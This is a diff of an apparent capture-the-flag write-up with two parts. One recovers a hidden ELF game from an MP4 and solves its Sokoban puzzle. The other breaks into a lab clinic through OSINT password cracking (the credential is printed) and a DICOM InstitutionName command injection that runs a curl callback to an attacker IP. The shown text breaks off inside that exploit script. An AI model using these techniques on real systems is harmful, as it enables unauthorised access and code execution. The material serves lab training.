@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-12-07 Mon 09:56 -->
+<!-- 2026-12-08 Tue 21:27 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Advent of Cyber 2026</title>
@@ -868,28 +868,61 @@ pre {
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#org215bddd">Side Quest 2</a></li>
-<li><a href="#org925312b">Challenge</a></li>
-<li><a href="#orgaa7a946">Summary of the path</a></li>
-<li><a href="#orgae08b52">Step 1 - Triage (dead ends worth ruling out)</a></li>
-<li><a href="#org35df9bb">Step 2 - Trailing free atom</a></li>
-<li><a href="#org1481866">Step 3 - Why the header works</a></li>
-<li><a href="#org415629d">Step 4 - Reconstruct and run</a></li>
-<li><a href="#orge7a34d5">Step 5 - The game (Sokoban)</a></li>
-<li><a href="#orgc98e30d">Step 6 - ASCII Map</a></li>
-<li><a href="#orgb1c2474">Step 7 - Solver</a></li>
-<li><a href="#org38a89f8">Step 8 - Result</a></li>
-<li><a href="#org6f28f67">Tooling notes</a></li>
+<li><a href="#org681a7b5">Side Quest 2</a>
+<ul>
+<li><a href="#orgb9b7a68">Challenge</a></li>
+<li><a href="#org844e21b">Summary of the path</a></li>
+<li><a href="#org283b2b4">Step 1 - Triage (dead ends worth ruling out)</a></li>
+<li><a href="#org999b583">Step 2 - Trailing free atom</a></li>
+<li><a href="#orgaf1e6a2">Step 3 - Why the header works</a></li>
+<li><a href="#org7670da6">Step 4 - Reconstruct and run</a></li>
+<li><a href="#orgdbdfe9e">Step 5 - The game (Sokoban)</a></li>
+<li><a href="#org941ff28">Step 6 - ASCII Map</a></li>
+<li><a href="#org3a0e998">Step 7 - Solver</a></li>
+<li><a href="#org58579c1">Step 8 - Result</a></li>
+<li><a href="#org6151a52">Tooling notes</a></li>
+</ul>
+</li>
+<li><a href="#org1719d9f">Side Quest 3</a>
+<ul>
+<li><a href="#orgd0ad012">Target</a></li>
+<li><a href="#orgb0d60a9">Scenario</a></li>
+<li><a href="#org87e0eb2">Phase 1 - OSINT -&gt; Credential Access</a>
+<ul>
+<li><a href="#orgc0ca43d">Site map (http://10.128.177.132:8080)</a></li>
+<li><a href="#org448f6d6">Methodology hint (in-fiction)</a></li>
+<li><a href="#org6e084f7">Target user: RidgeRunner<sub>84</sub> (= Ben Dit on PeakBook)</a></li>
+<li><a href="#orgc689cca">Cracked credential</a></li>
+<li><a href="#orgb89f11c">Session cookie structure (confirmed, not yet exploited)</a></li>
+</ul>
+</li>
+<li><a href="#org8ad2cf9">Phase 2 - DICOM Recon</a></li>
+<li><a href="#orgc947c58">Phase 3 - RCE via DICOM metadata injection</a>
+<ul>
+<li><a href="#org038cfe3">Vulnerability</a></li>
+<li><a href="#org1f0193f">Confirmation (out-of-band callback)</a></li>
+<li><a href="#orgedc7a4d">Exploitation - reverse shell</a></li>
+</ul>
+</li>
+<li><a href="#orge891c32">Phase 4 - Privilege Escalation (root)</a>
+<ul>
+<li><a href="#org101cf8f">Vulnerability</a></li>
+<li><a href="#org1867d9e">Exploitation</a></li>
+</ul>
+</li>
+<li><a href="#orgd47d824">Summary of the full chain</a></li>
+</ul>
+</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-org215bddd" class="outline-2">
-<h2 id="org215bddd">Side Quest 2</h2>
+<div id="outline-container-org681a7b5" class="outline-2">
+<h2 id="org681a7b5">Side Quest 2</h2>
+<div class="outline-text-2" id="text-org681a7b5">
 </div>
-
-<div id="outline-container-org925312b" class="outline-2">
-<h2 id="org925312b">Challenge</h2>
-<div class="outline-text-2" id="text-org925312b">
+<div id="outline-container-orgb9b7a68" class="outline-3">
+<h3 id="orgb9b7a68">Challenge</h3>
+<div class="outline-text-3" id="text-orgb9b7a68">
 <ul class="org-ul">
 <li>File: <code>challenge.mp4</code> (9,853,382 bytes, H.264 1920x1080 25 fps + AAC stereo, 46 s, yeti head on black)</li>
 <li>Hints from the poem:
@@ -901,9 +934,9 @@ pre {
 </ul>
 </div>
 </div>
-<div id="outline-container-orgaa7a946" class="outline-2">
-<h2 id="orgaa7a946">Summary of the path</h2>
-<div class="outline-text-2" id="text-orgaa7a946">
+<div id="outline-container-org844e21b" class="outline-3">
+<h3 id="org844e21b">Summary of the path</h3>
+<div class="outline-text-3" id="text-org844e21b">
 <ol class="org-ol">
 <li>MP4 container is valid, but a trailing <code>free</code> atom (7,487 bytes) carries a poem plus the tail of an ELF binary.</li>
 <li>The poem says to overwrite the first 64 bytes of the video with a hex-encoded ELF header found in the same atom.</li>
@@ -912,9 +945,9 @@ pre {
 </ol>
 </div>
 </div>
-<div id="outline-container-orgae08b52" class="outline-2">
-<h2 id="orgae08b52">Step 1 - Triage (dead ends worth ruling out)</h2>
-<div class="outline-text-2" id="text-orgae08b52">
+<div id="outline-container-org283b2b4" class="outline-3">
+<h3 id="org283b2b4">Step 1 - Triage (dead ends worth ruling out)</h3>
+<div class="outline-text-3" id="text-org283b2b4">
 <table border="2" cellspacing="0" cellpadding="6" rules="groups" frame="hsides">
 
 
@@ -974,7 +1007,7 @@ pre {
 <p>
 Box layout:
 </p>
-<pre class="example" id="org426f2a6">
+<pre class="example" id="org12690ac">
 0        32      ftyp
 32       36417   moov
 36449    8       free
@@ -983,9 +1016,9 @@ Box layout:
 </pre>
 </div>
 </div>
-<div id="outline-container-org35df9bb" class="outline-2">
-<h2 id="org35df9bb">Step 2 - Trailing free atom</h2>
-<div class="outline-text-2" id="text-org35df9bb">
+<div id="outline-container-org999b583" class="outline-3">
+<h3 id="org999b583">Step 2 - Trailing free atom</h3>
+<div class="outline-text-3" id="text-org999b583">
 <p>
 Payload starts at file offset <code>9845903</code> (atom start 9845895 + 8 byte header).
 </p>
@@ -1018,9 +1051,9 @@ Interpretation of the poem:
 </ul>
 </div>
 </div>
-<div id="outline-container-org1481866" class="outline-2">
-<h2 id="org1481866">Step 3 - Why the header works</h2>
-<div class="outline-text-2" id="text-org1481866">
+<div id="outline-container-orgaf1e6a2" class="outline-3">
+<h3 id="orgaf1e6a2">Step 3 - Why the header works</h3>
+<div class="outline-text-3" id="text-orgaf1e6a2">
 <p>
 Decoded header fields:
 </p>
@@ -1090,18 +1123,18 @@ Checks:
 </ul>
 </div>
 </div>
-<div id="outline-container-org415629d" class="outline-2">
-<h2 id="org415629d">Step 4 - Reconstruct and run</h2>
-<div class="outline-text-2" id="text-org415629d">
+<div id="outline-container-org7670da6" class="outline-3">
+<h3 id="org7670da6">Step 4 - Reconstruct and run</h3>
+<div class="outline-text-3" id="text-org7670da6">
 <p>
 Patch (Python):
 </p>
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>PYTHON</span><button class='copyBtn' name=btn_cf981b00b5594cd9a6f2b672e1c6ba9e>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>PYTHON</span><button class='copyBtn' name=btn_f50b1725acc44201b4a6b5116b4eb950>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_cf981b00b5594cd9a6f2b672e1c6ba9e=document.querySelector('button[name=btn_cf981b00b5594cd9a6f2b672e1c6ba9e]');
-copyBtnbtn_cf981b00b5594cd9a6f2b672e1c6ba9e.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`d = bytearray(open('challenge.mp4','rb').read())\nfree = bytes(d[9845895+8:])\ni = free.index(b'7f454c46')\nd[:64] = bytes.fromhex(free[i:i+128].decode())\nopen('game','wb').write(d)\n`);copyBtnbtn_cf981b00b5594cd9a6f2b672e1c6ba9e.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_cf981b00b5594cd9a6f2b672e1c6ba9e.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_f50b1725acc44201b4a6b5116b4eb950=document.querySelector('button[name=btn_f50b1725acc44201b4a6b5116b4eb950]');
+copyBtnbtn_f50b1725acc44201b4a6b5116b4eb950.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`d = bytearray(open('challenge.mp4','rb').read())\nfree = bytes(d[9845895+8:])\ni = free.index(b'7f454c46')\nd[:64] = bytes.fromhex(free[i:i+128].decode())\nopen('game','wb').write(d)\n`);copyBtnbtn_f50b1725acc44201b4a6b5116b4eb950.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f50b1725acc44201b4a6b5116b4eb950.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1116,11 +1149,11 @@ let res = copyTextToClipboard(`d = bytearray(open('challenge.mp4','rb').read())\
 Then:
 </p>
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SH</span><button class='copyBtn' name=btn_be0b96f4f5f84bff86cf9aab4cad6235>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SH</span><button class='copyBtn' name=btn_0206e6c77f2049f1b58a68b7de943c44>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_be0b96f4f5f84bff86cf9aab4cad6235=document.querySelector('button[name=btn_be0b96f4f5f84bff86cf9aab4cad6235]');
-copyBtnbtn_be0b96f4f5f84bff86cf9aab4cad6235.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`chmod +x game\nfile game      # ELF 64-bit LSB executable, x86-64, statically linked, no section header\n./game\n`);copyBtnbtn_be0b96f4f5f84bff86cf9aab4cad6235.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_be0b96f4f5f84bff86cf9aab4cad6235.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_0206e6c77f2049f1b58a68b7de943c44=document.querySelector('button[name=btn_0206e6c77f2049f1b58a68b7de943c44]');
+copyBtnbtn_0206e6c77f2049f1b58a68b7de943c44.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`chmod +x game\nfile game      # ELF 64-bit LSB executable, x86-64, statically linked, no section header\n./game\n`);copyBtnbtn_0206e6c77f2049f1b58a68b7de943c44.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_0206e6c77f2049f1b58a68b7de943c44.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1135,9 +1168,9 @@ file game      <span style="color: var(--clr-comment-delimiter); background-colo
 </ul>
 </div>
 </div>
-<div id="outline-container-orge7a34d5" class="outline-2">
-<h2 id="orge7a34d5">Step 5 - The game (Sokoban)</h2>
-<div class="outline-text-2" id="text-orge7a34d5">
+<div id="outline-container-orgdbdfe9e" class="outline-3">
+<h3 id="orgdbdfe9e">Step 5 - The game (Sokoban)</h3>
+<div class="outline-text-3" id="text-orgdbdfe9e">
 <p>
 On-screen text:
 </p>
@@ -1201,10 +1234,10 @@ Observations:
 </ul>
 </div>
 </div>
-<div id="outline-container-orgc98e30d" class="outline-2">
-<h2 id="orgc98e30d">Step 6 - ASCII Map</h2>
-<div class="outline-text-2" id="text-orgc98e30d">
-<pre class="example" id="org53cee80">
+<div id="outline-container-org941ff28" class="outline-3">
+<h3 id="org941ff28">Step 6 - ASCII Map</h3>
+<div class="outline-text-3" id="text-org941ff28">
+<pre class="example" id="orgcc51947">
 col:  34 35 36 37 38 39 40 41 42 43
 r12:   #  B  C  D  #  F  G  H  I  J     tiles (floor)
 r13:   .  .  #  .  .  .  .  .  .  #
@@ -1214,9 +1247,9 @@ r16:   .  .  .  #  .  .  #  #  #  #     start (@) at col 38 after reset
 </pre>
 </div>
 </div>
-<div id="outline-container-orgb1c2474" class="outline-2">
-<h2 id="orgb1c2474">Step 7 - Solver</h2>
-<div class="outline-text-2" id="text-orgb1c2474">
+<div id="outline-container-org3a0e998" class="outline-3">
+<h3 id="org3a0e998">Step 7 - Solver</h3>
+<div class="outline-text-3" id="text-org3a0e998">
 <ul class="org-ul">
 <li>Breadth-first search over (player position, positions of crates A B C D), about 14.5 million states, around one minute in Python.</li>
 <li>Goal: all four crates on tile cells in row 12 with x(A) &lt; x(B) &lt; x(C) &lt; x(D).</li>
@@ -1261,18 +1294,18 @@ r16:   .  .  .  #  .  .  #  #  #  #     start (@) at col 38 after reset
 <ul class="org-ul">
 <li>Shortest solution is 127 moves (wasd), starting from the reset position (press <code>r</code> first):</li>
 </ul>
-<pre class="example" id="org6cf5d7a">
+<pre class="example" id="org0e1f7b1">
 wdwsaaasaawwdwwddsddwddsdsdsaaaaaaddwwddaaaaswwaassdaassddwddsdwdddwwaaaaaswwaassdsdddwsaawwddwdddsssaaawwaassdsdwwwddaassdddww
 </pre>
 <ul class="org-ul">
 <li>Script: <code>solve_sokoban.py</code> (stdlib only).</li>
 </ul>
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>PYTHON</span><button class='copyBtn' name=btn_8038223a714c429ab5bbc26a05a09056>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>PYTHON</span><button class='copyBtn' name=btn_328a798b3f4f4c6a841dac35e2cfb0e5>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_8038223a714c429ab5bbc26a05a09056=document.querySelector('button[name=btn_8038223a714c429ab5bbc26a05a09056]');
-copyBtnbtn_8038223a714c429ab5bbc26a05a09056.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`  #!/usr/bin/env python3\n\"\"\"BFS solver for the side quest 2 Sokoban. Coordinates are terminal (col, row).\"\"\"\nfrom collections import deque\n\n# Map read from the screenshot colours. '#' wall, '.' floor, 'o' crate start.\n# String index 0 is terminal column 30. Row 12 is the letter-tile row.\n# (36,15) was drawn with the player highlight, so it is entered as floor.\nMAP = {\n    12: \"#####...#.....##\",\n    13: \"####..#......###\",\n    14: \"####.o.o#o##o.##\",\n    15: \"####.#........##\",\n    16: \"####...#..######\",\n}\nX0 = 30\nfloor = {(X0 + i, r) for r, s in MAP.items() for i, ch in enumerate(s) if ch in '.o'}\n\nTILES = {35: 'B', 36: 'C', 37: 'D', 39: 'F', 40: 'G', 41: 'H', 42: 'I', 43: 'J'}\nSTART_PLAYER = (38, 16)                                   # position after reset\nSTART_CRATES = ((42, 14), (35, 14), (37, 14), (39, 14))   # crates A, B, C, D\nDIRS = {'w': (0, -1), 's': (0, 1), 'a': (-1, 0), 'd': (1, 0)}\n\n\ndef solved(crates):\n    on_tiles = all(y == 12 and x in TILES for x, y in crates)\n    return on_tiles and crates[0][0] < crates[1][0] < crates[2][0] < crates[3][0]\n\n\nstart = (START_PLAYER, START_CRATES)\nprev = {start: None}\nqueue = deque([start])\nfound = None\nwhile queue and not found:\n    state = queue.popleft()\n    player, crates = state\n    if solved(crates):\n        found = state\n        break\n    for key, (dx, dy) in DIRS.items():\n        nxt = (player[0] + dx, player[1] + dy)\n        if nxt not in floor:\n            continue\n        new_crates = crates\n        if nxt in crates:                       # pushing a crate\n            beyond = (nxt[0] + dx, nxt[1] + dy)\n            if beyond not in floor or beyond in crates:\n                continue\n            i = crates.index(nxt)\n            new_crates = crates[:i] + (beyond,) + crates[i + 1:]\n        ns = (nxt, new_crates)\n        if ns not in prev:\n            prev[ns] = (state, key)\n            queue.append(ns)\n\nmoves, s = '', found\nwhile prev[s]:\n    s, k = prev[s]\n    moves = k + moves\nprint(len(moves), moves)\nprint('crates A,B,C,D on tiles:', [TILES[c[0]] for c in found[1]])\n`);copyBtnbtn_8038223a714c429ab5bbc26a05a09056.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8038223a714c429ab5bbc26a05a09056.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_328a798b3f4f4c6a841dac35e2cfb0e5=document.querySelector('button[name=btn_328a798b3f4f4c6a841dac35e2cfb0e5]');
+copyBtnbtn_328a798b3f4f4c6a841dac35e2cfb0e5.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`  #!/usr/bin/env python3\n\"\"\"BFS solver for the side quest 2 Sokoban. Coordinates are terminal (col, row).\"\"\"\nfrom collections import deque\n\n# Map read from the screenshot colours. '#' wall, '.' floor, 'o' crate start.\n# String index 0 is terminal column 30. Row 12 is the letter-tile row.\n# (36,15) was drawn with the player highlight, so it is entered as floor.\nMAP = {\n    12: \"#####...#.....##\",\n    13: \"####..#......###\",\n    14: \"####.o.o#o##o.##\",\n    15: \"####.#........##\",\n    16: \"####...#..######\",\n}\nX0 = 30\nfloor = {(X0 + i, r) for r, s in MAP.items() for i, ch in enumerate(s) if ch in '.o'}\n\nTILES = {35: 'B', 36: 'C', 37: 'D', 39: 'F', 40: 'G', 41: 'H', 42: 'I', 43: 'J'}\nSTART_PLAYER = (38, 16)                                   # position after reset\nSTART_CRATES = ((42, 14), (35, 14), (37, 14), (39, 14))   # crates A, B, C, D\nDIRS = {'w': (0, -1), 's': (0, 1), 'a': (-1, 0), 'd': (1, 0)}\n\n\ndef solved(crates):\n    on_tiles = all(y == 12 and x in TILES for x, y in crates)\n    return on_tiles and crates[0][0] < crates[1][0] < crates[2][0] < crates[3][0]\n\n\nstart = (START_PLAYER, START_CRATES)\nprev = {start: None}\nqueue = deque([start])\nfound = None\nwhile queue and not found:\n    state = queue.popleft()\n    player, crates = state\n    if solved(crates):\n        found = state\n        break\n    for key, (dx, dy) in DIRS.items():\n        nxt = (player[0] + dx, player[1] + dy)\n        if nxt not in floor:\n            continue\n        new_crates = crates\n        if nxt in crates:                       # pushing a crate\n            beyond = (nxt[0] + dx, nxt[1] + dy)\n            if beyond not in floor or beyond in crates:\n                continue\n            i = crates.index(nxt)\n            new_crates = crates[:i] + (beyond,) + crates[i + 1:]\n        ns = (nxt, new_crates)\n        if ns not in prev:\n            prev[ns] = (state, key)\n            queue.append(ns)\n\nmoves, s = '', found\nwhile prev[s]:\n    s, k = prev[s]\n    moves = k + moves\nprint(len(moves), moves)\nprint('crates A,B,C,D on tiles:', [TILES[c[0]] for c in found[1]])\n`);copyBtnbtn_328a798b3f4f4c6a841dac35e2cfb0e5.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_328a798b3f4f4c6a841dac35e2cfb0e5.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1340,13 +1373,13 @@ let res = copyTextToClipboard(`  #!/usr/bin/env python3\n\"\"\"BFS solver for th
 </div></div>
 </div>
 </div>
-<div id="outline-container-org38a89f8" class="outline-2">
-<h2 id="org38a89f8">Step 8 - Result</h2>
-<div class="outline-text-2" id="text-org38a89f8">
+<div id="outline-container-org58579c1" class="outline-3">
+<h3 id="org58579c1">Step 8 - Result</h3>
+<div class="outline-text-3" id="text-org58579c1">
 <p>
 Replaying the moves in the real game changes the tile row from <code>BCD FGHIJ</code> to:
 </p>
-<pre class="example" id="orgf8b9a85">
+<pre class="example" id="org9427429">
 BCA BGHCD
 </pre>
 <ul class="org-ul">
@@ -1355,13 +1388,342 @@ BCA BGHCD
 </ul>
 </div>
 </div>
-<div id="outline-container-org6f28f67" class="outline-2">
-<h2 id="org6f28f67">Tooling notes</h2>
-<div class="outline-text-2" id="text-org6f28f67">
+<div id="outline-container-org6151a52" class="outline-3">
+<h3 id="org6151a52">Tooling notes</h3>
+<div class="outline-text-3" id="text-org6151a52">
 <ul class="org-ul">
 <li>Everything was done on copies in a scratch directory. The patched ELF was executed only inside a disposable sandbox with a timeout. Run it in a VM if you do this yourself.</li>
 <li>Python helpers used: <code>struct</code> (box parser), <code>numpy/scipy/matplotlib</code> (spectrograms), <code>pyte</code> (terminal emulation, useful for driving the game but blind to cell colours), <code>PIL</code> (reading wall/floor colours from a screenshot).</li>
 </ul>
+</div>
+</div>
+</div>
+<div id="outline-container-org1719d9f" class="outline-2">
+<h2 id="org1719d9f">Side Quest 3</h2>
+<div class="outline-text-2" id="text-org1719d9f">
+</div>
+<div id="outline-container-orgd0ad012" class="outline-3">
+<h3 id="orgd0ad012">Target</h3>
+<div class="outline-text-3" id="text-orgd0ad012">
+<ul class="org-ul">
+<li>IP: 10.128.177.132 (reassigned to 10.128.161.224 partway through)</li>
+<li>Web app: 8080/tcp</li>
+<li>DICOM/PACS (Orthanc-based): 11112/tcp, Called AE Title <code>CCPACS7QK2XM4RT9</code></li>
+</ul>
+</div>
+</div>
+<div id="outline-container-orgb0d60a9" class="outline-3">
+<h3 id="orgb0d60a9">Scenario</h3>
+<div class="outline-text-3" id="text-orgb0d60a9">
+<p>
+Dr. Will (Cypher Creek Clinic) is being blackmailed by "Bandit Yeti." Objectives: trace the
+attacker's footprints, retrace the break-in, repeat it for the user flag, take full control
+for the root flag.
+</p>
+</div>
+</div>
+<div id="outline-container-org87e0eb2" class="outline-3">
+<h3 id="org87e0eb2">Phase 1 - OSINT -&gt; Credential Access</h3>
+<div class="outline-text-3" id="text-org87e0eb2">
+</div>
+<div id="outline-container-orgc0ca43d" class="outline-4">
+<h4 id="orgc0ca43d">Site map (<a href="http://10.128.177.132:8080">http://10.128.177.132:8080</a>)</h4>
+<div class="outline-text-4" id="text-orgc0ca43d">
+<p>
+Retro town portal ("CypherCreek Cyberspace") linking several apps, all served by one monolithic
+Flask app sharing a single <code>cc_session</code> cookie:
+</p>
+<ul class="org-ul">
+<li><code>/towncryer/</code> - forum (CryerBB 2.0.6)</li>
+<li><code>/peakbook/</code> - social network, login-only</li>
+<li><code>/trekkie/</code> - fitness tracker, public activity feed</li>
+<li><code>/handlehunter</code> - cross-site username search</li>
+</ul>
+</div>
+</div>
+<div id="outline-container-org448f6d6" class="outline-4">
+<h4 id="org448f6d6">Methodology hint (in-fiction)</h4>
+<div class="outline-text-4" id="text-org448f6d6">
+<p>
+Forum thread "Password managers - worth it?" (<code>/towncryer/thread/7</code>): RidgeRunner<sub>84</sub> boasts about
+reusing the same password everywhere; F1r3wall<sub>Phil</sub> describes cracking someone's login by building
+a wordlist from their own public posts. This is the room's intended methodology.
+</p>
+</div>
+</div>
+<div id="outline-container-org6e084f7" class="outline-4">
+<h4 id="org6e084f7">Target user: RidgeRunner<sub>84</sub> (= Ben Dit on PeakBook)</h4>
+<div class="outline-text-4" id="text-org6e084f7">
+<p>
+OSINT across his Town Cryer posts and Trekkie activity log placed him repeatedly near Clinic Road
+at night, consistent with the "Bandit Yeti" stalker figure. A colleague identified the actual
+clue location: a forum post with the hint "Managers" plus "cherries and a year."
+</p>
+</div>
+</div>
+<div id="outline-container-orgc689cca" class="outline-4">
+<h4 id="orgc689cca">Cracked credential</h4>
+<div class="outline-text-4" id="text-orgc689cca">
+<ul class="org-ul">
+<li>Username: <code>RidgeRunner_84</code></li>
+<li>Password: <code>Cherrypie1991</code></li>
+<li>Confirmed working on both <code>/towncryer/login</code> and <code>/peakbook/login</code> (password reuse across apps,
+as the forum thread predicted).</li>
+</ul>
+</div>
+</div>
+<div id="outline-container-orgb89f11c" class="outline-4">
+<h4 id="orgb89f11c">Session cookie structure (confirmed, not yet exploited)</h4>
+<div class="outline-text-4" id="text-orgb89f11c">
+<p>
+Decoding the shared <code>cc_session</code> cookie (itsdangerous-signed Flask session) after logging into
+both apps:
+</p>
+<div class='org-src-wrapper'>
+<div class='org-src-bar'><span class='srcLangLabel'>JSON</span><button class='copyBtn' name=btn_886a7b964cde47d3a22e282e007cfc13>&#10697;</button>
+<script type='text/javascript'>
+var copyBtnbtn_886a7b964cde47d3a22e282e007cfc13=document.querySelector('button[name=btn_886a7b964cde47d3a22e282e007cfc13]');
+copyBtnbtn_886a7b964cde47d3a22e282e007cfc13.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`{\"_permanent\": true, \"cryer_uid\": 12, \"peakbook_uid\": 14}\n`);copyBtnbtn_886a7b964cde47d3a22e282e007cfc13.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_886a7b964cde47d3a22e282e007cfc13.innerHTML = '&#10697;'}, 3000);
+});
+</script>
+</div><div class="org-src-container">
+<pre class="src src-json"><code>{<span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">"_permanent"</span>: <span style="color: var(--clr-constant); background-color: var(--bg-constant);">true</span>, <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">"cryer_uid"</span>: <span style="color: var(--clr-constant); background-color: var(--bg-constant);">12</span>, <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">"peakbook_uid"</span>: <span style="color: var(--clr-constant); background-color: var(--bg-constant);">14</span>}
+</code></pre>
+</div></div>
+<p>
+Confirms both apps run under one Flask secret key. <code>cryer_uid 12</code> = RidgeRunner<sub>84</sub>/Ben Dit.
+<code>admin</code> (first forum account, id likely 1) and Dr Will Wellby (<code>peakbook_uid 11</code>) are the
+privileged targets for a future forged-cookie attempt if needed - not required for the path
+below, which got in a different way.
+</p>
+</div>
+</div>
+</div>
+<div id="outline-container-org8ad2cf9" class="outline-3">
+<h3 id="org8ad2cf9">Phase 2 - DICOM Recon</h3>
+<div class="outline-text-3" id="text-org8ad2cf9">
+<ul class="org-ul">
+<li>Dr Will Wellby's PeakBook profile (a RadiantView Modality Console screenshot) leaked the PACS
+config: Called AE Title <code>CCPACS7QK2XM4RT9</code>, port 11112.</li>
+<li><p>
+Verified reachable with <code>dcmtk</code>:
+</p>
+<div class='org-src-wrapper'>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_8282972fc3154f399c2d6b5dfa577a0f>&#10697;</button>
+<script type='text/javascript'>
+var copyBtnbtn_8282972fc3154f399c2d6b5dfa577a0f=document.querySelector('button[name=btn_8282972fc3154f399c2d6b5dfa577a0f]');
+copyBtnbtn_8282972fc3154f399c2d6b5dfa577a0f.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`echoscu -aec CCPACS7QK2XM4RT9 -aet PWNSCU 10.128.177.132 11112\n`);copyBtnbtn_8282972fc3154f399c2d6b5dfa577a0f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8282972fc3154f399c2d6b5dfa577a0f.innerHTML = '&#10697;'}, 3000);
+});
+</script>
+</div><div class="org-src-container">
+<pre class="src src-shell"><code>echoscu -aec CCPACS7QK2XM4RT9 -aet PWNSCU 10.128.177.132 11112
+</code></pre>
+</div></div>
+<p>
+C-ECHO succeeded; <code>storescu</code> pushes to the same AE title/port also succeed.
+</p></li>
+</ul>
+</div>
+</div>
+<div id="outline-container-orgc947c58" class="outline-3">
+<h3 id="orgc947c58">Phase 3 - RCE via DICOM metadata injection</h3>
+<div class="outline-text-3" id="text-orgc947c58">
+</div>
+<div id="outline-container-org038cfe3" class="outline-4">
+<h4 id="org038cfe3">Vulnerability</h4>
+<div class="outline-text-4" id="text-org038cfe3">
+<p>
+The PACS server (or an associated report-processing job) passes the DICOM
+<code>InstitutionName</code> tag (0008,0080, VR=LO, 64-char limit) into a shell command unsanitized.
+Shell metacharacters in that field achieve command injection on C-STORE.
+</p>
+</div>
+</div>
+<div id="outline-container-org1f0193f" class="outline-4">
+<h4 id="org1f0193f">Confirmation (out-of-band callback)</h4>
+<div class="outline-text-4" id="text-org1f0193f">
+<div class='org-src-wrapper'>
+<div class='org-src-bar'><span class='srcLangLabel'>PYTHON</span><button class='copyBtn' name=btn_a67c5602ab3443b6ab1c6e1f533c14ff>&#10697;</button>
+<script type='text/javascript'>
+var copyBtnbtn_a67c5602ab3443b6ab1c6e1f533c14ff=document.querySelector('button[name=btn_a67c5602ab3443b6ab1c6e1f533c14ff]');
+copyBtnbtn_a67c5602ab3443b6ab1c6e1f533c14ff.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`import pydicom\nfrom pydicom.data import get_testdata_file\nfrom pydicom.uid import generate_uid\n\nATTACKER_IP = \"<own tun0 IP>\"\n\nds = pydicom.dcmread(get_testdata_file('CT_small.dcm'))\nds.file_meta.MediaStorageSOPInstanceUID = generate_uid()\nds.SOPInstanceUID = ds.file_meta.MediaStorageSOPInstanceUID\nds.StudyInstanceUID = generate_uid()\nds.SeriesInstanceUID = generate_uid()\n\nds.InstitutionName = f\"x;curl -s http://{ATTACKER_IP}:8000/HIT_InstitutionName;\"\nds.save_as(\"inj.dcm\", write_like_original=False)\n`);copyBtnbtn_a67c5602ab3443b6ab1c6e1f533c14ff.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a67c5602ab3443b6ab1c6e1f533c14ff.innerHTML = '&#10697;'}, 3000);
+});
+</script>
+</div><div class="org-src-container">
+<pre class="src src-python"><code><span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">import</span> pydicom
+<span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">from</span> pydicom.data <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">import</span> get_testdata_file
+<span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">from</span> pydicom.uid <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">import</span> generate_uid
+
+<span style="color: var(--clr-variable); background-color: var(--bg-variable);">ATTACKER_IP</span> <span style="color: #ffffff;">=</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"&lt;own tun0 IP&gt;"</span>
+
+<span style="color: var(--clr-variable); background-color: var(--bg-variable);">ds</span> <span style="color: #ffffff;">=</span> pydicom.dcmread(get_testdata_file(<span style="color: var(--clr-string); background-color: var(--bg-string);">'CT_small.dcm'</span>))
+ds.file_meta.<span style="color: var(--clr-variable); background-color: var(--bg-variable);">MediaStorageSOPInstanceUID</span> <span style="color: #ffffff;">=</span> generate_uid()
+ds.<span style="color: var(--clr-variable); background-color: var(--bg-variable);">SOPInstanceUID</span> <span style="color: #ffffff;">=</span> ds.file_meta.MediaStorageSOPInstanceUID
